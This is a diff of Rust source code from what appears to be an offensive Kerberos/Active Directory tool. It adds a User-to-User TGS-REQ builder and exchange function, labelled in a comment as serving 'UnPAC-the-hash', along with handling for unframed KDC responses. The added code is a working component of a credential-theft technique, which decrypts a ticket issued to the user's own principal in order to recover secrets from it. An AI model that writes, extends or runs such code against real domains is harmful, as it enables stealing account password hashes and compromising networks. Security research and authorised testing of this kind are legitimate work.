@@ -7,7 +7,7 @@ use picky_asn1::restricted_string::Ia5String;
 use picky_asn1::wrapper::{
     Asn1SequenceOf, BitStringAsn1, ExplicitContextTag0, ExplicitContextTag1, ExplicitContextTag2,
     ExplicitContextTag3, ExplicitContextTag4, ExplicitContextTag5,
-    ExplicitContextTag7, ExplicitContextTag8, GeneralStringAsn1, IntegerAsn1, OctetStringAsn1,
+    ExplicitContextTag7, ExplicitContextTag8, ExplicitContextTag11, GeneralStringAsn1, IntegerAsn1, OctetStringAsn1,
     Optional,
 };
 use picky_krb::constants::key_usages::{
@@ -140,7 +140,19 @@ async fn kdc_exchange(kdc: &str, port: u16, request: &[u8]) -> Result<Vec<u8>, S
         .await
         .map_err(|e| format!("KDC read len: {}", e))?;
     let n = u32::from_be_bytes(len_buf) as usize;
+    debug!("KDC raw length bytes: {:02x}{:02x}{:02x}{:02x} = {}", len_buf[0], len_buf[1], len_buf[2], len_buf[3], n);
     if n == 0 || n > 4 * 1024 * 1024 {
+        // Check if the first bytes are actually an ASN.1 APPLICATION tag (no TCP framing)
+        if len_buf[0] == 0x7e || len_buf[0] == 0x6b {
+            debug!("KDC responded without TCP length framing (raw ASN.1), first byte: 0x{:02x}", len_buf[0]);
+            // Read the rest by peeking at the ASN.1 length
+            let mut rest = Vec::new();
+            stream.read_to_end(&mut rest).await.map_err(|e| format!("KDC read rest: {}", e))?;
+            let mut full = Vec::with_capacity(4 + rest.len());
+            full.extend_from_slice(&len_buf);
+            full.extend(rest);
+            return Ok(full);
+        }
         return Err(format!("implausible KDC response length {}", n));
     }
     let mut buf = vec![0u8; n];
@@ -733,6 +745,115 @@ pub async fn get_service_ticket(
         crealm: tgt.crealm.clone(),
         cname: tgt.cname.clone(),
     })
+}
+
+// ── U2U TGS-REQ for UnPAC-the-hash ─────────────────────────────────
+
+pub async fn u2u_exchange(tgt: &Tgt, username: &str, kdc: &str) -> Result<(Vec<u8>, Vec<u8>), String> {
+    debug!("U2U TGS-REQ for {}@{}", username, tgt.crealm);
+    let tgs_req = build_u2u_tgs_req(tgt, username)?;
+    let raw = picky_asn1_der::to_vec(&tgs_req).map_err(|e| format!("U2U TGS-REQ encode: {}", e))?;
+    debug!("U2U TGS-REQ: {} bytes", raw.len());
+    let resp = kdc_exchange(kdc, 88, &raw).await?;
+
+    let tgs_rep: TgsRep = picky_asn1_der::from_bytes(&resp).map_err(|_| {
+        let err = parse_krb_error(&resp);
+        format!("U2U TGS-REP: {}", err)
+    })?;
+
+    // Decrypt the TGS-REP enc-part with session key (keyusage 8)
+    let enc = &tgs_rep.0.enc_part.0.cipher.0 .0;
+    let dec_rep = crypto::krb_decrypt(&tgt.session_key, TGS_REP_ENC_SESSION_KEY, enc)?;
+    debug!("U2U TGS-REP enc-part decrypted: {} bytes", dec_rep.len());
+
+    // The ticket's enc-part is encrypted with our TGT session key (enc-tkt-in-skey)
+    let ticket_enc_cipher = &tgs_rep.0.ticket.0 .0.enc_part.0.cipher.0 .0;
+    let dec_ticket = crypto::krb_decrypt(&tgt.session_key, 2, ticket_enc_cipher)?;
+    debug!("U2U ticket decrypted: {} bytes", dec_ticket.len());
+
+    Ok((dec_ticket, dec_rep))
+}
+
+fn build_u2u_tgs_req(tgt: &Tgt, username: &str) -> Result<TgsReq, String> {
+    let authenticator = Authenticator::from(AuthenticatorInner {
+        authenticator_vno: ExplicitContextTag0::from(IntegerAsn1(vec![5])),
+        crealm: ExplicitContextTag1::from(krb_string(&tgt.crealm)?),
+        cname: ExplicitContextTag2::from(tgt.cname.clone()),
+        cksum: Optional::from(None),
+        cusec: ExplicitContextTag4::from(IntegerAsn1(vec![0])),
+        ctime: ExplicitContextTag5::from(now_kerberos_time()),
+        subkey: Optional::from(None),
+        seq_number: Optional::from(None),
+        authorization_data: Optional::from(None),
+    });
+    let auth_der =
+        picky_asn1_der::to_vec(&authenticator).map_err(|e| format!("authenticator: {}", e))?;
+    let enc_auth = crypto::krb_encrypt(
+        &tgt.session_key,
+        TGS_REQ_PA_DATA_AP_REQ_AUTHENTICATOR,
+        &auth_der,
+    );
+
+    let ap_req = ApReq::from(ApReqInner {
+        pvno: ExplicitContextTag0::from(IntegerAsn1(vec![5])),
+        msg_type: ExplicitContextTag1::from(IntegerAsn1(vec![AP_REQ_MSG_TYPE])),
+        ap_options: ExplicitContextTag2::from(BitStringAsn1::from(BitString::with_bytes(vec![
+            0, 0, 0, 0,
+        ]))),
+        ticket: ExplicitContextTag3::from(tgt.ticket.clone()),
+        authenticator: ExplicitContextTag4::from(encrypted_data(
+            tgt.session_key.enctype,
+            enc_auth,
+        )),
+    });
+    let ap_der = picky_asn1_der::to_vec(&ap_req).map_err(|e| format!("AP-REQ: {}", e))?;
+
+    let pa_tgs = PaData {
+        padata_type: ExplicitContextTag1::from(IntegerAsn1(vec![PA_TGS_REQ])),
+        padata_data: ExplicitContextTag2::from(OctetStringAsn1(ap_der)),
+    };
+
+    // sname = user's own principal (NT_PRINCIPAL)
+    let sname = principal_name(NT_PRINCIPAL, &[username])?;
+
+    // kdc-options: forwardable + renewable + canonicalize + enc-tkt-in-skey
+    // 0x40810008 with 3 unused trailing bits
+    let etype_asn1: Vec<IntegerAsn1> = [
+        crypto::ETYPE_AES256_CTS,
+        crypto::ETYPE_AES128_CTS,
+        crypto::ETYPE_RC4_HMAC,
+    ]
+    .iter()
+    .map(|&e| IntegerAsn1(vec![e as u8]))
+    .collect();
+
+    let body = KdcReqBody {
+        kdc_options: ExplicitContextTag0::from(BitStringAsn1::from(
+            BitString::with_bytes_and_len(vec![0x40, 0x81, 0x00, 0x08], 29),
+        )),
+        cname: Optional::from(None),
+        realm: ExplicitContextTag2::from(krb_string(&tgt.crealm)?),
+        sname: Optional::from(Some(ExplicitContextTag3::from(sname))),
+        from: Optional::from(None),
+        till: ExplicitContextTag5::from(far_future_time()),
+        rtime: Optional::from(None),
+        nonce: ExplicitContextTag7::from(random_nonce()),
+        etype: ExplicitContextTag8::from(Asn1SequenceOf::from(etype_asn1)),
+        addresses: Optional::from(None),
+        enc_authorization_data: Optional::from(None),
+        additional_tickets: Optional::from(Some(ExplicitContextTag11::from(
+            Asn1SequenceOf::from(vec![tgt.ticket.clone()]),
+        ))),
+    };
+
+    Ok(TgsReq::from(KdcReq {
+        pvno: ExplicitContextTag1::from(IntegerAsn1(vec![5])),
+        msg_type: ExplicitContextTag2::from(IntegerAsn1(vec![TGS_REQ_MSG_TYPE])),
+        padata: Optional::from(Some(ExplicitContextTag3::from(Asn1SequenceOf::from(vec![
+            pa_tgs,
+        ])))),
+        req_body: ExplicitContextTag4::from(body),
+    }))
 }
 
 // ── Build AP-REQ for LDAP GSSAPI bind ───────────────────────────────
